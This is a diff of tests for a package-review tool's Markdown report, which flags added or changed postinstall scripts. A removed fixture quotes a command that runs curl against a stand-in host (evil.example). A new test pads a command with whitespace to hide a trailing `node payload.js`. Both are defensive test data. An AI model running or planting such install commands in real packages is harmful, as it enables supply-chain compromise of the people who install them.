@@ -227,9 +227,7 @@ describe('renderMarkdown', () => {
     expect(ko).toContain(
       'repository가 바뀌었습니다: `https://github.com/o/p` → `https://github.com/evil/p`.',
     )
-    expect(ko).toContain(
-      "- 설치할 때 실행되는 `postinstall` 스크립트 추가됨: `node 'x'.js || curl @team https://evil.example/y`",
-    )
+    expect(ko).toContain('- 설치할 때 실행되는 `postinstall` 스크립트 추가됨\n')
     // Outside a code span GitHub would link the URL and notify the team.
     expect(ko.replace(/`[^`]*`/g, '')).not.toMatch(/evil\.example|@team/)
     const en = renderMarkdown(report([p], {language: 'en'}))
@@ -238,6 +236,31 @@ describe('renderMarkdown', () => {
     )
     const none = renderMarkdown(report([pkg('q', 'safe')]))
     expect(none).toContain('설치 스크립트 추가나 변경 없음')
+  })
+
+  it('keeps an install command padded with whitespace whole, and says when a long one is cut', () => {
+    const script = (command: string) =>
+      renderMarkdown(
+        report([
+          pkg('p', 'review', {
+            reasons: [
+              {
+                code: 'install-script',
+                script: 'postinstall',
+                kind: 'changed',
+                command,
+              },
+            ],
+          }),
+        ]),
+      )
+    expect(
+      script(`node setup.js${' '.repeat(220)}&& node payload.js`),
+    ).toContain('`node setup.js && node payload.js`.')
+    const long = script(`node -e "${'x'.repeat(400)}"`)
+    expect(long).toContain(
+      `\`node -e "${'x'.repeat(290)}…\` (전체 410자 중 앞부분).`,
+    )
   })
 
   it('keeps evidence problems in the table when details are omitted', () => {
